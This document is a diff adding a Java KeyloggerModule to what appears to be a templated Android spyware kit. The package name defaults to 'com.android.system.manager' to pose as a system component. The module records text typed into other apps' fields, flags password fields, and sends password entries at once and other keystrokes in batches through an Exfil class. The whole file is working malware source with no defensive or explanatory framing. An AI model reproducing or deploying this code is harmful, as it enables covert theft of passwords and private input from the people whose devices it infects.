@@ -1,0 +1,91 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+import java.util.concurrent.ConcurrentLinkedQueue;
+
+public class KeyloggerModule {
+    private static volatile boolean enabled = false;
+    private static final ConcurrentLinkedQueue<String> buffer = new ConcurrentLinkedQueue<>();
+    private static final int MAX_BUFFER = 500;
+    private static final int AUTO_FLUSH = 200;
+    private static String lastText = "";
+    private static String lastPkg = "";
+    private static String lastField = "";
+
+    public static void start() {
+        enabled = true;
+        Exfil.send("KEYLOG", "started");
+    }
+
+    public static void stop() {
+        enabled = false;
+        Exfil.send("KEYLOG", "stopped");
+    }
+
+    public static boolean isEnabled() { return enabled; }
+
+    public static void onTextChanged(String pkg, String fieldId, String text, boolean isPassword) {
+        if (!enabled) return;
+        if (text == null || text.isEmpty()) return;
+
+        if (text.equals(lastText) && pkg.equals(lastPkg) && fieldId.equals(lastField)) return;
+
+        String diff = text;
+        if (pkg.equals(lastPkg) && fieldId.equals(lastField) && text.startsWith(lastText)) {
+            diff = text.substring(lastText.length());
+            if (diff.isEmpty()) { lastText = text; return; }
+        }
+
+        lastText = text;
+        lastPkg = pkg;
+        lastField = fieldId;
+
+        long ts = System.currentTimeMillis();
+        String entry = ts + "|" + pkg + "|" + fieldId
+            + (isPassword ? "|PWD" : "") + "|" + diff;
+
+        buffer.offer(entry);
+        while (buffer.size() > MAX_BUFFER) buffer.poll();
+
+        if (isPassword) {
+            Exfil.send("KEYLOG_PWD", entry);
+        }
+
+        if (buffer.size() >= AUTO_FLUSH) {
+            flush();
+        }
+    }
+
+    public static void flush() {
+        if (buffer.isEmpty()) return;
+        StringBuilder sb = new StringBuilder();
+        String e;
+        while ((e = buffer.poll()) != null) {
+            if (sb.length() > 0) sb.append("\n");
+            sb.append(e);
+        }
+        Exfil.send("KEYLOG_DUMP", sb.toString());
+    }
+
+    public static String getBuffer() {
+        if (buffer.isEmpty()) return "empty";
+        StringBuilder sb = new StringBuilder();
+        for (String e : buffer) {
+            if (sb.length() > 0) sb.append("\n");
+            sb.append(e);
+        }
+        return sb.toString();
+    }
+
+    public static void clear() {
+        buffer.clear();
+        lastText = "";
+        lastPkg = "";
+        lastField = "";
+    }
+
+    public static String status() {
+        return "enabled=" + enabled + " buffered=" + buffer.size();
+    }
+}
